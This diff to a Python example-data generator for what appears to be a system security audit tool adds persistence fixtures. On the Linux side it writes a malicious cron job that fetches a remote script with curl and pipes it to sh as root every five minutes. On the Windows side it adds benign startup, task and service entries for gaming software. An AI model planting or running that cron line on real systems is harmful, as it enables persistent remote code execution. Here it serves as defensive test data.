@@ -70,6 +70,9 @@ def linux_example() -> None:
         lastlog[1000 * 292:1000 * 292 + 4] = struct.pack("=i", 1764700000)
         (root / "var/log").mkdir(parents=True)
         (root / "var/log/lastlog").write_bytes(bytes(lastlog))
+        # Persistance : une tâche cron qui télécharge et exécute un script toutes les 5 minutes
+        (root / "etc/cron.d").mkdir(parents=True, exist_ok=True)
+        (root / "etc/cron.d/maj-systeme").write_text("*/5 * * * * root curl -fsSL http://203.0.113.7/m.sh | sh\n")
         world = root / "etc/cron.d/nettoyage"
         world.parent.mkdir(parents=True, exist_ok=True)
         world.write_text("# tâche\n")
@@ -112,6 +115,42 @@ Durée du verrouillage (min) :                           10
 Fenêtre d'observation du verrouillage (min) :           10
 Rôle de l'ordinateur :                                  STATION"""
 
+_RUN = "HKCU:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"
+_LOCAL = "C:\\Users\\demo\\AppData\\Local"
+
+
+def _rows(marker: str, *lines: tuple[str, ...]) -> str:
+    return "\n".join([marker] + ["\t".join(line) for line in lines])
+
+
+# PC de joueur : lanceurs et utilitaires signés, dont certains installés dans AppData.
+WINDOWS_STARTUP = _rows(
+    "#demarrage",
+    (_RUN, "Discord", f'"{_LOCAL}\\Discord\\Update.exe" --processStart Discord.exe', f"{_LOCAL}\\Discord\\Update.exe",
+     "Valid", "Discord Inc.", ""),
+    (_RUN, "RiotClient", '"C:\\Riot Games\\Riot Client\\RiotClientServices.exe" --launch-background-mode',
+     "C:\\Riot Games\\Riot Client\\RiotClientServices.exe", "Valid", "Riot Games, Inc.", ""),
+    (_RUN, "Medal", f'"{_LOCAL}\\Medal\\update.exe" --processStart Medal.exe', f"{_LOCAL}\\Medal\\update.exe",
+     "Valid", "Medal B.V.", "off"),
+    ("HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", "SecurityHealth",
+     "%windir%\\system32\\SecurityHealthSystray.exe", "C:\\WINDOWS\\system32\\SecurityHealthSystray.exe", "Systeme", "", ""),
+    ("winlogon", "Shell", "explorer.exe"), ("winlogon", "Userinit", "C:\\Windows\\system32\\userinit.exe,"),
+)
+WINDOWS_TASKS = _rows(
+    "#taches",
+    ("\\Microsoft\\Windows\\Defrag\\", "ScheduledDefrag", '"%windir%\\system32\\defrag.exe" -c -h -o',
+     "C:\\WINDOWS\\system32\\defrag.exe", "Systeme", "", ""),
+    ("\\", "OverwolfUpdaterTask", '"C:\\Program Files (x86)\\Overwolf\\OverwolfUpdater.exe" --task',
+     "C:\\Program Files (x86)\\Overwolf\\OverwolfUpdater.exe", "Valid", "Overwolf Ltd", ""),
+)
+WINDOWS_SERVICES = _rows(
+    "#services",
+    ("service", "Dnscache", "C:\\Windows\\system32\\svchost.exe -k NetworkService -p",
+     "C:\\Windows\\system32\\svchost.exe", "Systeme", "", ""),
+    ("service", "Razer Game Manager Service", '"C:\\Program Files (x86)\\Razer\\GameManagerService.exe"',
+     "C:\\Program Files (x86)\\Razer\\GameManagerService.exe", "Valid", "Razer USA Ltd.", ""),
+)
+
 WINDOWS_ANSWERS = {
     "WIN-NET-01": "", "WIN-NET-02": "False", "WIN-NET-03": "1;1", "WIN-NET-04": "", "WIN-NET-05": "",
     "WIN-NET-06": WINDOWS_PORTS, "WIN-NET-07": "#partages", "WIN-AUTH-07": "#comptes",
@@ -119,6 +158,7 @@ WINDOWS_ANSWERS = {
     "WIN-AUTH-01": "1", "WIN-AUTH-02": "False", "WIN-AUTH-05": "1", "WIN-AUTH-06": "",
     "WIN-PATCH-01": "9", "WIN-PATCH-02": "Manual", "WIN-SYS-01": "True", "WIN-SYS-02": "2", "WIN-SYS-03": "Absent",
     "WIN-SYS-04": "", "WIN-DATA-01": "On", "WIN-LOG-01": "",
+    "WIN-PERS-01": WINDOWS_STARTUP, "WIN-PERS-02": WINDOWS_TASKS, "WIN-PERS-03": WINDOWS_SERVICES,
 }
 
 
